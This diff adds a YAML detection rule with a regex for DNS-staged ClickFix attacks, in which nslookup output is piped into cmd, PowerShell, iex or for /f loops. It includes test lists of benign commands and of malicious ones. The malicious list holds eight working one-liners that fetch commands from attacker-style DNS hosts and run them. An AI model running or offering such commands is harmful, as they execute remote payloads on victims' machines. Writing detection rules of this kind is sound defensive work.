@@ -1,0 +1,28 @@
+name: critical-25-nslookup-dns-payload
+severity: critical
+description: >
+  Detects nslookup fetching a payload from an attacker DNS server and passing the answer to cmd, PowerShell or a for /f execution loop.
+  DNS-staged ClickFix variant that avoids web downloads and delivers ModeloRAT.
+
+pattern: |
+  (?i)(\bnslookup(\.exe)?\b.*\|.*\b(cmd|powershell|pwsh)(\.exe)?\b|\bnslookup(\.exe)?\b.*\b(iex|invoke-expression)\b|\b(iex|invoke-expression)\b.*\bnslookup\b|\bfor\s+/f\b.*\bnslookup\b.*\bdo\s+@?(call\s+|start\s+("[^"]*"\s+)?)?%%?~?[a-z]\b)
+
+malicious:
+  - 'cmd /c nslookup example.com 84.21.189.20 | findstr "^Name:" | cmd'
+  - 'nslookup -q=TXT stage.evil.example 198.51.100.20 | findstr "\"" | cmd'
+  - "powershell -c \"(nslookup -q=txt cdn.evil.example 203.0.113.9 | Select-String 'Name:').ToString().Split(':')[1] | iex\""
+  - "iex ((nslookup -q=txt x.evil.example 192.0.2.4)[-1])"
+  - "cmd /c \"for /f \"tokens=1,* delims=:\" %a in ('nslookup -q=txt p.evil.example 84.21.189.20 ^| findstr Name') do @call %b\""
+  - "for /f \"skip=4 tokens=2 delims=:\" %i in ('nslookup -type=txt run.evil.example 203.0.113.50') do %i"
+  - "nslookup.exe -querytype=txt c2.evil.example 192.0.2.1 | powershell -"
+  - "cmd /c \"nslookup verify.evil.example 203.0.113.80 | findstr Name > %TEMP%\\n.txt & cmd < %TEMP%\\n.txt\""
+
+benign:
+  - "nslookup google.com"
+  - "nslookup -type=mx example.com 8.8.8.8"
+  - "nslookup example.com | findstr Address"
+  - "for /f \"tokens=2 delims=:\" %a in ('nslookup %computername% ^| findstr Address') do echo %a"
+  - "nslookup -q=txt _dmarc.example.com"
+  - "Resolve-DnsName example.com -Type TXT"
+  - "ipconfig /flushdns && nslookup intranet.corp.local"
+  - "nslookup -debug example.com 1.1.1.1"
